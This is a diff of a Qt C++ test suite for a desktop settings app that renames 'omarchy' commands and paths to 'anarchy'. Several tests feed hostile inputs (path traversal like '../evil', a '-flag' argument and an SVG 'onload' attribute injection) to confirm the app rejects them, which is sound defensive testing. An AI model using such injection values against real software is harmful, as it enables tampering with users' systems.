-                  "  \"setup.default.agent.claude\": {\"label\":\"Claude\",\"action\":\"omarchy-default-agent claude\"},\n"
-                  "  \"setup.default.agent.hermes\": {\"label\":\"Hermes\",\"action\":\"omarchy-default-agent hermes\"},\n"
-                  "  \"install.ai.claude\": {\"label\":\"Claude Desktop\",\"action\":\"c\",\"disabled\":\"omarchy-pkg-present claude-desktop\"},\n"
+                  "  \"setup.default.agent.claude\": {\"label\":\"Claude\",\"action\":\"anarchy-default-agent claude\"},\n"
+                  "  \"setup.default.agent.hermes\": {\"label\":\"Hermes\",\"action\":\"anarchy-default-agent hermes\"},\n"
+                  "  \"install.ai.claude\": {\"label\":\"Claude Desktop\",\"action\":\"c\",\"disabled\":\"anarchy-pkg-present claude-desktop\"},\n"
                   "  \"remove.ai.claude\": {\"label\":\"Claude Desktop\",\"action\":\"rc\"},\n"
                   "  \"remove.ai.hermes\": {\"label\":\"Hermes Desktop\",\"action\":\"rh\"},\n"
                   "  \"install.style.theme\": {\"label\":\"Theme\",\"action\":\"t\"}\n"
@@ -1862,7 +1862,7 @@ private slots:
                                 "ai.claude"}));
         QCOMPARE(all["agent.claude"].value("installId").toString(), QString("setup.default.agent.claude"));
         QCOMPARE(all["agent.claude"].value("category").toString(), QString("agent"));
-        // The agent menu has no installed check; omarchy-default-agent's own is used.
+        // The agent menu has no installed check; anarchy-default-agent's own is used.
         QVERIFY(all["agent.claude"].value("known").toBool());
         // Hermes comes with its desktop app, so removing it is the app's
         // removal; Claude Desktop's removal is not the Claude agent's.
@@ -1953,7 +1953,7 @@ private slots:
         writeText(theirs, fakeElf(""));
         const QString ourEntry = paths.data + "/applications/appimage-atomic-chat.desktop";
         writeText(ourEntry, "[Desktop Entry]\nType=Application\nName=atomic-chat-2.3.5-linux-x86_64\nExec=\"" + ours.toUtf8()
-                  + "\" %U\nX-Omasettings-AppImage=true\n");
+                  + "\" %U\nX-Den-AppImage=true\n");
         writeText(paths.data + "/applications/other.desktop", "[Desktop Entry]\nName=other-1.0\nExec=\"" + theirs.toUtf8() + "\"\n");
         writeText(paths.downloads + "/new-tool-2.0-x86_64.AppImage", fakeElf(""));
         Store store(paths, sys.exec());
@@ -1986,7 +1986,7 @@ private slots:
         const QString entry = readText(paths.data + "/applications/appimage-fresh-1.0.desktop");
         QVERIFY(entry.contains("Name=Fresh\n"));
         QVERIFY(entry.contains("Exec=\"" + to + "\" %U"));
-        QVERIFY(entry.contains("X-Omasettings-AppImage=true"));
+        QVERIFY(entry.contains("X-Den-AppImage=true"));
         // Adding it again is refused rather than overwriting it.
         writeText(from, fakeElf(""));
         QVERIFY(!store.act("appimage.add", {from}).isEmpty());
@@ -2006,17 +2006,17 @@ private slots:
         // One named the usual way, one with no extension at all.
         writeText(paths.downloads + "/Tool-1.0.AppImage", fakeElf(""));
         writeText(paths.downloads + "/Bare", fakeElf(""));
-        sys.answer("omarchy-file-select --title Choose AppImages --multiple",
+        sys.answer("anarchy-file-select --title Choose AppImages --multiple",
                    (paths.downloads + "/Tool-1.0.AppImage\n" + paths.downloads + "/Bare\n").toUtf8());
         Store store(paths, sys.exec());
         QCOMPARE(store.act("appimage.add", {}), QString());
         QVERIFY(QFileInfo::exists(paths.home + "/Applications/Tool-1.0.AppImage"));
         QVERIFY(QFileInfo::exists(paths.home + "/Applications/Bare"));
-        QVERIFY(!sys.calls.filter("omarchy-file-select").first().contains("--extensions"));
+        QVERIFY(!sys.calls.filter("anarchy-file-select").first().contains("--extensions"));
 
         // Whatever else is picked is refused.
         writeText(paths.downloads + "/notes.txt", "hello");
-        sys.answer("omarchy-file-select --title Choose AppImages --multiple", (paths.downloads + "/notes.txt\n").toUtf8());
+        sys.answer("anarchy-file-select --title Choose AppImages --multiple", (paths.downloads + "/notes.txt\n").toUtf8());
         QVERIFY(store.act("appimage.add", {}).contains("not an AppImage"));
         QVERIFY(QFileInfo::exists(paths.downloads + "/notes.txt"));
     }
@@ -2029,7 +2029,7 @@ private slots:
         const QString tool = paths.home + "/Applications/tool-1.0-x86_64.AppImage";
         writeText(tool, fakeElf("gh-releases-zsync|Me|tool|latest|tool-*.zsync"));
         writeText(paths.data + "/applications/appimage-tool-1.0-x86_64.desktop",
-                  "[Desktop Entry]\nName=Tool\nExec=\"" + tool.toUtf8() + "\" %U\nX-AppImage-Version=1.0\nX-Omasettings-AppImage=true\n");
+                  "[Desktop Entry]\nName=Tool\nExec=\"" + tool.toUtf8() + "\" %U\nX-AppImage-Version=1.0\nX-Den-AppImage=true\n");
         writeText(paths.home + "/Applications/Other-1.0.AppImage", fakeElf(""));
         // By who publishes it, whatever the file is called.
         writeText(paths.downloads + "/Tool_v1.2_amd64.AppImage", fakeElf("gh-releases-zsync|me|tool|latest|tool-*.zsync"));
@@ -2107,7 +2107,7 @@ private slots:
         QVERIFY(!entry.contains("Secret"));
         // An escaped line break in a value is left out rather than passed on.
         QVERIFY(!entry.contains("Comment="));
-        const QString icon = paths.data + "/icons/omasettings-appimages/tool-1.0.png";
+        const QString icon = paths.data + "/icons/den-appimages/tool-1.0.png";
         QVERIFY(entry.contains("Icon=" + icon + "\n"));
         QCOMPARE(readText(icon), QString("png"));
 
@@ -2189,7 +2189,7 @@ private slots:
         QCOMPARE(found.value("status").toString(), QString("available"));
         QCOMPARE(found.value("url").toString(), QString("https://github.com/me/tool/releases/download/v2/Tool-2.0-x86_64.AppImage"));
         QCOMPARE(store.appImageUpdateCommand(image, command), QString());
-        QCOMPARE(command.first(), QString("omarchy-launch-floating-terminal-with-presentation"));
+        QCOMPARE(command.first(), QString("anarchy-launch-floating-terminal-with-presentation"));
         QVERIFY(command.last().contains("sha1sum -c"));
         // The download can't be sent to plain http by a redirect either.
         QVERIFY(command.last().contains("curl -fL --proto =https --proto-redir =https "));
@@ -2211,7 +2211,7 @@ private slots:
     void defaultAppsOfferWhatIsInstalled() {
         QTemporaryDir dir;
         FakeSystem sys;
-        // Installed is the command Omarchy's default-app scripts look for.
+        // Installed is the command Anarchy's default-app scripts look for.
         for (const char *command : {"kitty", "subl", "zeditor", "firefox"}) {
             const QString path = dir.path() + "/bin/" + QString::fromUtf8(command);
             writeText(path, "#!/bin/sh\n");
@@ -2230,32 +2230,32 @@ private slots:
     void appsAreInstalledAndRemovedOnlyTheMenusWay() {
         QTemporaryDir dir;
         FakeSystem sys;
-        writeText(dir.path() + "/omarchy/default/omarchy/omarchy-menu.jsonc",
+        writeText(dir.path() + "/anarchy/default/anarchy/anarchy-menu.jsonc",
                   "{\n"
-                  "  \"install.browser.zen\": {\"label\":\"Zen\",\"action\":\"omarchy-install-browser zen\",\"disabled\":\"omarchy-pkg-present zen-browser-bin\"},\n"
-                  "  \"remove.browser.zen\": {\"label\":\"Zen\",\"action\":\"omarchy-remove-browser zen\"},\n"
-                  "  \"setup.default.agent.codex\": {\"label\":\"Codex\",\"action\":\"omarchy-default-agent codex\"},\n"
-                  "  \"install.terminal.kitty\": {\"label\":\"Kitty\",\"action\":\"k\",\"disabled\":\"omarchy-pkg-present kitty\"},\n"
-                  "  \"install.terminal.foot\": {\"label\":\"Foot\",\"action\":\"f\",\"disabled\":\"omarchy-pkg-present foot\"},\n"
+                  "  \"install.browser.zen\": {\"label\":\"Zen\",\"action\":\"anarchy-install-browser zen\",\"disabled\":\"anarchy-pkg-present zen-browser-bin\"},\n"
+                  "  \"remove.browser.zen\": {\"label\":\"Zen\",\"action\":\"anarchy-remove-browser zen\"},\n"
+                  "  \"setup.default.agent.codex\": {\"label\":\"Codex\",\"action\":\"anarchy-default-agent codex\"},\n"
+                  "  \"install.terminal.kitty\": {\"label\":\"Kitty\",\"action\":\"k\",\"disabled\":\"anarchy-pkg-present kitty\"},\n"
+                  "  \"install.terminal.foot\": {\"label\":\"Foot\",\"action\":\"f\",\"disabled\":\"anarchy-pkg-present foot\"},\n"
                   "  \"install.browser\": {\"label\":\"Browser\"},\n"
                   "  \"learn.arch\": {\"label\":\"Arch\",\"action\":\"xdg-open https://wiki.archlinux.org\"}\n"
                   "}\n");
         // Kitty is the terminal in use.
-        sys.answer("omarchy-default-terminal", "kitty\n");
+        sys.answer("anarchy-default-terminal", "kitty\n");
         Store store(pathsIn(dir), sys.exec());
         QStringList command;
         QCOMPARE(store.softwareCommand("software.run", "install.browser.zen", command), QString());
-        QCOMPARE(command, (QStringList{"bash", "-c", "omarchy-install-browser zen"}));
+        QCOMPARE(command, (QStringList{"bash", "-c", "anarchy-install-browser zen"}));
         command.clear();
         QCOMPARE(store.softwareCommand("software.run", "remove.browser.zen", command), QString());
-        QCOMPARE(command.last(), QString("omarchy-remove-browser zen"));
+        QCOMPARE(command.last(), QString("anarchy-remove-browser zen"));
         command.clear();
         QCOMPARE(store.softwareCommand("software.run", "setup.default.agent.codex", command), QString());
-        QCOMPARE(command.last(), QString("omarchy-default-agent codex"));
+        QCOMPARE(command.last(), QString("anarchy-default-agent codex"));
         command.clear();
         QCOMPARE(store.softwareCommand("software.drop", "agent.codex", command), QString());
         // An agent mise installed comes out of mise, in a terminal.
-        QCOMPARE(command.first(), QString("omarchy-launch-floating-terminal-with-presentation"));
+        QCOMPARE(command.first(), QString("anarchy-launch-floating-terminal-with-presentation"));
         QVERIFY(command.last().contains("mise uninstall --all \"$agent_tool\""));
         QVERIFY(command.last().contains("set -- 'codex'"));
         // Only install and remove items, and only ones that do something.
@@ -2265,7 +2265,7 @@ private slots:
 
         command.clear();
         QCOMPARE(store.softwareCommand("software.drop", "terminal.foot", command), QString());
-        QCOMPARE(command, (QStringList{"omarchy-launch-floating-terminal-with-presentation", "omarchy-pkg-drop 'foot'"}));
+        QCOMPARE(command, (QStringList{"anarchy-launch-floating-terminal-with-presentation", "anarchy-pkg-drop 'foot'"}));
         // Not one the menu can remove itself, and never the terminal in use.
         QVERIFY(!store.softwareCommand("software.drop", "browser.zen", command).isEmpty());
         QVERIFY(!store.softwareCommand("software.drop", "nope", command).isEmpty());
@@ -2275,7 +2275,7 @@ private slots:
     void aBrokenMenuFileIsLeftAlone() {
         QTemporaryDir dir;
         FakeSystem sys;
-        const QString menu = dir.path() + "/config/omarchy/extensions/omarchy-menu.jsonc";
+        const QString menu = dir.path() + "/config/anarchy/extensions/anarchy-menu.jsonc";
         writeText(menu, "[1, 2]\n");
         Store store(pathsIn(dir), sys.exec());
         QVERIFY(!store.act("menu.hide", {"learn"}).isEmpty());
@@ -2289,48 +2289,48 @@ private slots:
         Store store(pathsIn(dir), sys.exec());
         // Toggles that only flip run only when the state differs.
         QCOMPARE(store.write("display.laptopScreen", true), QString());
-        QVERIFY(!sys.calls.join("|").contains("omarchy-hyprland-monitor-internal toggle"));
+        QVERIFY(!sys.calls.join("|").contains("anarchy-hyprland-monitor-internal toggle"));
         QCOMPARE(store.write("display.laptopScreen", false), QString());
-        QVERIFY(sys.calls.contains("omarchy-hyprland-monitor-internal toggle"));
+        QVERIFY(sys.calls.contains("anarchy-hyprland-monitor-internal toggle"));
         QCOMPARE(store.write("display.mirror", true), QString());
-        QVERIFY(sys.calls.contains("omarchy-hyprland-monitor-internal-mirror toggle"));
-        sys.answer("omarchy-bar get omarchy.power showPercentage", "true");
+        QVERIFY(sys.calls.contains("anarchy-hyprland-monitor-internal-mirror toggle"));
+        sys.answer("anarchy-bar get anarchy.power showPercentage", "true");
         sys.calls.clear();
         QCOMPARE(store.write("bar.batteryPercentage", true), QString());
         QVERIFY(!sys.calls.join("|").contains("togglePercentage"));
         QCOMPARE(store.write("desktop.oneWindowRatio", true), QString());
-        QVERIFY(sys.calls.contains("omarchy-hyprland-toggle single-window-aspect-ratio on"));
+        QVERIFY(sys.calls.contains("anarchy-hyprland-toggle single-window-aspect-ratio on"));
         // Every clock style the menu offers.
         QCOMPARE(store.write("general.clockFormat", "yyyy-MM-dd HH:mm"), QString());
         QCOMPARE(store.write("general.clockVerticalFormat", "HH\nmm"), QString());
-        QVERIFY(sys.calls.contains("omarchy-bar set omarchy.clock verticalFormat HH\nmm"));
+        QVERIFY(sys.calls.contains("anarchy-bar set anarchy.clock verticalFormat HH\nmm"));
         // Fonts and terminals only from the menu's own list.
         QCOMPARE(store.terminalCommand("font:iosevka"),
-                 (QStringList{"omarchy-install-font", "Iosevka", "ttf-iosevka-nerd", "Iosevka Nerd Font Mono"}));
+                 (QStringList{"anarchy-install-font", "Iosevka", "ttf-iosevka-nerd", "Iosevka Nerd Font Mono"}));
         QVERIFY(store.terminalCommand("font:../evil").isEmpty());
-        QCOMPARE(store.terminalCommand("hybridGpu"), (QStringList{"omarchy-toggle-hybrid-gpu"}));
+        QCOMPARE(store.terminalCommand("hybridGpu"), (QStringList{"anarchy-toggle-hybrid-gpu"}));
         // Reminders, panels, and plugin copies are checked.
         QCOMPARE(store.act("reminder.set", {30, "Tea"}), QString());
-        QVERIFY(sys.calls.contains("omarchy-reminder 30 Tea"));
+        QVERIFY(sys.calls.contains("anarchy-reminder 30 Tea"));
         QVERIFY(store.act("reminder.set", {5000, ""}).contains("24 hours"));
-        QVERIFY(store.act("summon", {"omarchy.anything"}).contains("Unknown panel"));
-        QCOMPARE(store.act("summon", {"omarchy.wifiqr"}), QString());
-        QVERIFY(sys.calls.contains("omarchy-shell shell summon omarchy.wifiqr"));
-        QVERIFY(store.act("plugin.clone", {"someone.widget"}).contains("Omarchy's own"));
-        QCOMPARE(store.act("plugin.clone", {"omarchy.clock"}), QString());
-        QVERIFY(sys.calls.contains("omarchy-plugin-clone omarchy.clock"));
+        QVERIFY(store.act("summon", {"anarchy.anything"}).contains("Unknown panel"));
+        QCOMPARE(store.act("summon", {"anarchy.wifiqr"}), QString());
+        QVERIFY(sys.calls.contains("anarchy-shell shell summon anarchy.wifiqr"));
+        QVERIFY(store.act("plugin.clone", {"someone.widget"}).contains("Anarchy's own"));
+        QCOMPARE(store.act("plugin.clone", {"anarchy.clock"}), QString());
+        QVERIFY(sys.calls.contains("anarchy-plugin-clone anarchy.clock"));
     }
 
     // ---- Restore Defaults ------------------------------------------------------------
-    void panesGoBackToWhatOmarchyShips() {
+    void panesGoBackToWhatAnarchyShips() {
         QTemporaryDir dir;
         FakeSystem sys;
-        writeText(dir.path() + "/omarchy/config/omarchy/shell.json", R"({"idle":{"screensaver":150,"lock":300},"dock":{"pinned":["foot"]}})");
-        writeText(dir.path() + "/config/omarchy/shell.json", R"({"idle":{"screensaver":600,"lock":900}})");
-        writeText(dir.path() + "/omarchy/default/hypr/input.lua", "local non_latin_layouts =\n  \" ara ru \"\n");
+        writeText(dir.path() + "/anarchy/config/anarchy/shell.json", R"({"idle":{"screensaver":150,"lock":300},"dock":{"pinned":["foot"]}})");
+        writeText(dir.path() + "/config/anarchy/shell.json", R"({"idle":{"screensaver":600,"lock":900}})");
+        writeText(dir.path() + "/anarchy/default/hypr/input.lua", "local non_latin_layouts =\n  \" ara ru \"\n");
         sys.answer("hyprctl -j getoption input:kb_layout", R"({"str":"us,ara"})");
         sys.answer("hyprctl -j getoption input:kb_options", R"({"str":"compose:ralt"})");
-        sys.answer("omarchy-bar get omarchy.clock format", "h:mm AP");
+        sys.answer("anarchy-bar get anarchy.clock format", "h:mm AP");
         Store store(pathsIn(dir), sys.exec());
 
         // What would change is listed first, with the value it goes back to.
@@ -2341,17 +2341,17 @@ private slots:
         QCOMPARE(store.read("lock.screensaverAfter").toInt(), 150);
         QCOMPARE(store.read("lock.lockAfter").toInt(), 300);
 
-        // Omarchy's keyboard options: Compose on Shift+Caps, and both Alts
+        // Anarchy's keyboard options: Compose on Shift+Caps, and both Alts
         // to switch since Arabic can't type Latin.
         QCOMPARE(store.resetPane("keyboard"), QString());
         QCOMPARE(store.managedState().value("hypr").toObject().value("input:kb_options").toString(),
-                 QString("omarchy:shift_caps_compose,grp:alts_toggle"));
+                 QString("anarchy:shift_caps_compose,grp:alts_toggle"));
 
-        // The bar goes back through Omarchy's own reset; the clock too.
+        // The bar goes back through Anarchy's own reset; the clock too.
         QCOMPARE(store.resetPane("bar"), QString());
-        QVERIFY(sys.calls.contains("omarchy-bar defaults"));
+        QVERIFY(sys.calls.contains("anarchy-bar defaults"));
         QCOMPARE(store.resetPane("general"), QString());
-        QVERIFY(sys.calls.contains("omarchy-bar set omarchy.clock format dddd HH:mm"));
+        QVERIFY(sys.calls.contains("anarchy-bar set anarchy.clock format dddd HH:mm"));
         // Personal settings are never part of a reset.
         QVERIFY(!sys.calls.join("|").contains("hostnamectl set-hostname"));
         QVERIFY(store.managedState().value("hypr").toObject().value("input:kb_layout").isUndefined());
@@ -2362,28 +2362,28 @@ private slots:
         QTemporaryDir dir;
         FakeSystem sys;
         sys.answer("hyprctl -j getoption decoration:rounding", R"({"int":6})");
-        writeText(dir.path() + "/state/omarchy/current/theme/colors.toml", "foreground = \"#112233\"\n");
+        writeText(dir.path() + "/state/anarchy/current/theme/colors.toml", "foreground = \"#112233\"\n");
         Paths paths = pathsIn(dir);
         paths.data = dir.path() + "/data";
         Store store(paths, sys.exec());
         QCOMPARE(store.writeThemedIcon(), QString());
-        const QString svg = readText(dir.path() + "/data/icons/hicolor/scalable/apps/omasettings.svg");
+        const QString svg = readText(dir.path() + "/data/icons/hicolor/scalable/apps/den.svg");
         QVERIFY(svg.contains(R"(fill="#112233" fill-opacity="0.07")"));
         QVERIFY(svg.contains(R"(fill="#112233" fill-opacity="0.8")"));
         QVERIFY(svg.contains(R"(rx="64.0")"));
-        // The hook goes in through Omarchy's own installer, once.
+        // The hook goes in through Anarchy's own installer, once.
         QCOMPARE(store.ensureIconHook(), QString());
-        QVERIFY(sys.calls.join("|").contains("omarchy-hook-install theme-set "));
-        writeText(dir.path() + "/config/omarchy/hooks/theme-set.d/omasettings-icon", "x");
+        QVERIFY(sys.calls.join("|").contains("anarchy-hook-install theme-set "));
+        writeText(dir.path() + "/config/anarchy/hooks/theme-set.d/den-icon", "x");
         sys.calls.clear();
         QCOMPARE(store.ensureIconHook(), QString());
-        QVERIFY(!sys.calls.join("|").contains("omarchy-hook-install"));
+        QVERIFY(!sys.calls.join("|").contains("anarchy-hook-install"));
         // A foreground that isn't a plain hex color never reaches the file:
         // the default color is drawn instead, or nothing at all.
-        writeText(dir.path() + "/state/omarchy/current/theme/colors.toml", "foreground = \"red\\\" onload\"\n");
+        writeText(dir.path() + "/state/anarchy/current/theme/colors.toml", "foreground = \"red\\\" onload\"\n");
         store.writeThemedIcon();
-        QVERIFY(!readText(dir.path() + "/data/icons/hicolor/scalable/apps/omasettings.svg").contains("onload"));
-        writeText(dir.path() + "/state/omarchy/current/theme/colors.toml", "foreground = \"red\"\n");
+        QVERIFY(!readText(dir.path() + "/data/icons/hicolor/scalable/apps/den.svg").contains("onload"));
+        writeText(dir.path() + "/state/anarchy/current/theme/colors.toml", "foreground = \"red\"\n");
         QVERIFY(store.writeThemedIcon().contains("isn't a color"));
     }
 
@@ -2420,19 +2420,19 @@ private slots:
                               "desktop.gaps", "lock.lockAfter", "bar.batteryPercentage", "sound.outputVolume",
                               "keyboard.repeatRate", "desktop.borderSize"};
         QStringList ids, lists;
-        StateWatcher::resolve(rules, all, p.state + "/omarchy/notifications/quiet.json", ids, lists);
+        StateWatcher::resolve(rules, all, p.state + "/anarchy/notifications/quiet.json", ids, lists);
         QCOMPARE(ids, QStringList{"notifications.doNotDisturb"});
 
         // A toggle's file appearing in its directory.
         ids.clear();
-        StateWatcher::resolve(rules, all, p.state + "/omarchy/toggles/hypr/no-animations.lua", ids, lists);
+        StateWatcher::resolve(rules, all, p.state + "/anarchy/toggles/hypr/no-animations.lua", ids, lists);
         QVERIFY(ids.contains("appearance.animations"));
         QVERIFY(ids.contains("desktop.gaps"));
         QVERIFY(!ids.contains("notifications.doNotDisturb"));
 
         ids.clear();
         lists.clear();
-        StateWatcher::resolve(rules, all, p.config + "/omarchy/shell.json", ids, lists);
+        StateWatcher::resolve(rules, all, p.config + "/anarchy/shell.json", ids, lists);
         QVERIFY(ids.contains("lock.lockAfter"));
         QVERIFY(ids.contains("bar.batteryPercentage"));
         QVERIFY(lists.contains("bar"));
@@ -2443,7 +2443,7 @@ private slots:
 
         // Something else beside a watched file is nothing.
         ids.clear();
-        StateWatcher::resolve(rules, all, p.config + "/omarchy/other.json", ids, lists);
+        StateWatcher::resolve(rules, all, p.config + "/anarchy/other.json", ids, lists);
         QVERIFY(ids.isEmpty());
     }
 
@@ -2477,26 +2477,26 @@ private slots:
     void backendShowsChangesMadeElsewhere() {
         QTemporaryDir dir;
         const Paths p = pathsIn(dir);
-        QDir().mkpath(p.state + "/omarchy/notifications");
-        writeText(p.state + "/omarchy/notifications/quiet.json", "{\"dnd\":false}");
+        QDir().mkpath(p.state + "/anarchy/notifications");
+        writeText(p.state + "/anarchy/notifications/quiet.json", "{\"dnd\":false}");
         auto sys = std::make_shared<FakeSystem>();
-        sys->answer("omarchy-shell notifications isDnd", "off");
+        sys->answer("anarchy-shell notifications isDnd", "off");
         Backend backend(std::make_shared<Store>(p, sys->exec()));
         backend.watch(false);
         backend.refresh("notifications.doNotDisturb");
         QTRY_COMPARE(backend.values().value("notifications.doNotDisturb"), QVariant(false));
 
-        sys->answer("omarchy-shell notifications isDnd", "on");
+        sys->answer("anarchy-shell notifications isDnd", "on");
         // The shell writes beside the file and renames it over.
-        writeText(p.state + "/omarchy/notifications/quiet.json.tmp", "{\"dnd\":true}");
-        QVERIFY(QFile::remove(p.state + "/omarchy/notifications/quiet.json"));
-        QVERIFY(QFile::rename(p.state + "/omarchy/notifications/quiet.json.tmp",
-                              p.state + "/omarchy/notifications/quiet.json"));
+        writeText(p.state + "/anarchy/notifications/quiet.json.tmp", "{\"dnd\":true}");
+        QVERIFY(QFile::remove(p.state + "/anarchy/notifications/quiet.json"));
+        QVERIFY(QFile::rename(p.state + "/anarchy/notifications/quiet.json.tmp",
+                              p.state + "/anarchy/notifications/quiet.json"));
         QTRY_COMPARE(backend.values().value("notifications.doNotDisturb"), QVariant(true));
 
         // And written in place.
-        sys->answer("omarchy-shell notifications isDnd", "off");
-        writeText(p.state + "/omarchy/notifications/quiet.json", "{\"dnd\":false}   ");
+        sys->answer("anarchy-shell notifications isDnd", "off");
+        writeText(p.state + "/anarchy/notifications/quiet.json", "{\"dnd\":false}   ");
         QTRY_COMPARE(backend.values().value("notifications.doNotDisturb"), QVariant(false));
     }
 
@@ -2720,30 +2720,30 @@ private slots:
                      qPrintable(file + " is not in resources.qrc"));
     }
 
-    // ---- Omarchy 4.6 features ---------------------------------------------------------
-    void omarchy46IconSetsDockAndRegionSettings() {
+    // ---- Anarchy 4.6 features ---------------------------------------------------------
+    void anarchy46IconSetsDockAndRegionSettings() {
         QTemporaryDir dir;
         FakeSystem sys;
         // Icon sets: built-in Papercraft + user-added Custom Icons + Original.
-        writeText(dir.path() + "/omarchy/icons/papercraft/preview.png", "png");
-        writeText(dir.path() + "/config/omarchy/icons/custom-icons/preview.png", "png");
-        sys.answer("omarchy-icons-current", "Papercraft\n");
-        sys.answer("omarchy-icons-list", "Papercraft\nCustom Icons\nOriginal\n");
+        writeText(dir.path() + "/anarchy/icons/papercraft/preview.png", "png");
+        writeText(dir.path() + "/config/anarchy/icons/custom-icons/preview.png", "png");
+        sys.answer("anarchy-icons-current", "Papercraft\n");
+        sys.answer("anarchy-icons-list", "Papercraft\nCustom Icons\nOriginal\n");
         // Dock visibility & background.
-        sys.answer("omarchy-dock visibility", "first-app\n");
-        sys.answer("omarchy-dock background", "glassy\n");
+        sys.answer("anarchy-dock visibility", "first-app\n");
+        sys.answer("anarchy-dock background", "glassy\n");
         // Region formats & edition.
-        sys.answer("omarchy-region-formats", "en-GB\n");
-        sys.answer("omarchy-region-formats list", "en-US\tEnglish (US)\t1,234.56 · 12/31/2026\nen-GB\tEnglish (UK)\t1,234.56 · 31/12/2026\n");
-        sys.answer("omarchy-region", "cn\n");
-        sys.answer("omarchy-device-keyboard-toprow", "fnkeys\n");
+        sys.answer("anarchy-region-formats", "en-GB\n");
+        sys.answer("anarchy-region-formats list", "en-US\tEnglish (US)\t1,234.56 · 12/31/2026\nen-GB\tEnglish (UK)\t1,234.56 · 31/12/2026\n");
+        sys.answer("anarchy-region", "cn\n");
+        sys.answer("anarchy-device-keyboard-toprow", "fnkeys\n");
         // Game Vibes git repo in ~/Games/vibes.
         QDir().mkpath(dir.path() + "/home/Games/vibes/snake/.git");
-        // Stub executables so Store::launch finds them in m_paths.omarchy/bin.
-        for (const char *bin : {"omarchy-launch-editor", "omarchy-system", "omarchy-restart-browser",
-                                "omarchy-launch-floating-terminal-with-presentation",
-                                "omarchy-setup-security-fingerprint"}) {
-            const QString p = dir.path() + "/omarchy/bin/" + QString::fromUtf8(bin);
+        // Stub executables so Store::launch finds them in m_paths.anarchy/bin.
+        for (const char *bin : {"anarchy-launch-editor", "anarchy-system", "anarchy-restart-browser",
+                                "anarchy-launch-floating-terminal-with-presentation",
+                                "anarchy-setup-security-fingerprint"}) {
+            const QString p = dir.path() + "/anarchy/bin/" + QString::fromUtf8(bin);
             writeText(p, "#!/bin/sh\n");
             QFile::setPermissions(p, QFile::ReadOwner | QFile::WriteOwner | QFile::ExeOwner);
         }
@@ -2768,85 +2768,85 @@ private slots:
         QVERIFY(icons[2].toMap().value("stock").toBool());
         QVERIFY(!icons[2].toMap().value("custom").toBool());
         QCOMPARE(store.write("appearance.icons", "Custom Icons"), QString());
-        QVERIFY(sys.calls.contains("omarchy-icons-set Custom Icons"));
+        QVERIFY(sys.calls.contains("anarchy-icons-set Custom Icons"));
         QVERIFY(!store.write("appearance.icons", "../evil").isEmpty());
         QCOMPARE(store.act("icons.install", {"https://github.com/someone/my-icons"}), QString());
-        QVERIFY(sys.calls.contains("omarchy-icons-install https://github.com/someone/my-icons"));
+        QVERIFY(sys.calls.contains("anarchy-icons-install https://github.com/someone/my-icons"));
         QVERIFY(!store.act("icons.install", {"not-a-url"}).isEmpty());
         QCOMPARE(store.act("icons.remove", {"custom-icons"}), QString());
-        QVERIFY(sys.calls.contains("omarchy-icons-remove custom-icons"));
+        QVERIFY(sys.calls.contains("anarchy-icons-remove custom-icons"));
         QVERIFY(!store.act("icons.remove", {"papercraft"}).isEmpty());
 
         // Dock visibility/background & Clear bar default, plus shell.json fallbacks.
         QCOMPARE(store.read("desktop.dockVisibility").toString(), QString("first-app"));
         QCOMPARE(store.write("desktop.dockVisibility", "hidden"), QString());
-        QVERIFY(sys.calls.contains("omarchy-dock visibility hidden"));
+        QVERIFY(sys.calls.contains("anarchy-dock visibility hidden"));
         QCOMPARE(store.read("desktop.dockBackground").toString(), QString("glassy"));
         QCOMPARE(store.write("desktop.dockBackground", "none"), QString());
-        QVERIFY(sys.calls.contains("omarchy-dock background none"));
+        QVERIFY(sys.calls.contains("anarchy-dock background none"));
         QCOMPARE(store.read("appearance.barBackground").toString(), QString("none"));
-        // Fallback to shell.json when omarchy-dock produces no output (including legacy autohide).
-        sys.answer("omarchy-dock visibility", "");
-        sys.answer("omarchy-dock background", "");
-        writeText(dir.path() + "/config/omarchy/shell.json", R"({"dock":{"autohide":true,"background":"none"}})");
+        // Fallback to shell.json when anarchy-dock produces no output (including legacy autohide).
+        sys.answer("anarchy-dock visibility", "");
+        sys.answer("anarchy-dock background", "");
+        writeText(dir.path() + "/config/anarchy/shell.json", R"({"dock":{"autohide":true,"background":"none"}})");
         QCOMPARE(store.read("desktop.dockVisibility").toString(), QString("hidden"));
         QCOMPARE(store.read("desktop.dockBackground").toString(), QString("none"));
-        writeText(dir.path() + "/config/omarchy/shell.json", R"({"dock":{"visibility":"always"}})");
+        writeText(dir.path() + "/config/anarchy/shell.json", R"({"dock":{"visibility":"always"}})");
         QCOMPARE(store.read("desktop.dockVisibility").toString(), QString("always"));
         QCOMPARE(store.read("desktop.dockBackground").toString(), QString("auto"));
         // Desktop & Dock Restore Defaults resets dock visibility and background.
         QCOMPARE(store.resetPane("desktop"), QString());
-        QVERIFY(sys.calls.contains("omarchy-dock visibility first-app"));
+        QVERIFY(sys.calls.contains("anarchy-dock visibility first-app"));
         // Dock pinning/unpinning/ordering accepts spaces (e.g. "Game Vibes") and rejects unsafe ids.
         QCOMPARE(store.act("dock.pin", {"Game Vibes"}), QString());
-        QVERIFY(sys.calls.contains("omarchy-dock pin Game Vibes"));
+        QVERIFY(sys.calls.contains("anarchy-dock pin Game Vibes"));
         QCOMPARE(store.act("dock.unpin", {"Game Vibes"}), QString());
-        QVERIFY(sys.calls.contains("omarchy-dock unpin Game Vibes"));
+        QVERIFY(sys.calls.contains("anarchy-dock unpin Game Vibes"));
         QCOMPARE(store.act("dock.order", {"folio", "Game Vibes"}), QString());
-        QVERIFY(sys.calls.contains("omarchy-dock pinned folio Game Vibes"));
+        QVERIFY(sys.calls.contains("anarchy-dock pinned folio Game Vibes"));
         QVERIFY(!store.act("dock.pin", {"../evil"}).isEmpty());
         QVERIFY(!store.act("dock.pin", {"-flag"}).isEmpty());
         QVERIFY(!store.act("dock.pin", {"a/b"}).isEmpty());
         // Original icon set can never be removed even if a folder of that name exists.
-        QDir().mkpath(dir.path() + "/config/omarchy/icons/original");
+        QDir().mkpath(dir.path() + "/config/anarchy/icons/original");
         QVERIFY(!store.act("icons.remove", {"original"}).isEmpty());
 
         // Region formats, edition, AliDNS, keyboard top row, gameExtras.
         QCOMPARE(store.read("general.formats").toString(), QString("en-GB"));
         QCOMPARE(store.list("regionFormats").toList().size(), 2);
         QCOMPARE(store.write("general.formats", "default"), QString());
-        QVERIFY(sys.calls.contains("omarchy-region-formats default"));
+        QVERIFY(sys.calls.contains("anarchy-region-formats default"));
         QVERIFY(!store.write("general.formats", "bad/format").isEmpty());
         QCOMPARE(store.write("network.dns", "AliDNS"), QString());
-        QVERIFY(sys.calls.contains("omarchy-dns AliDNS"));
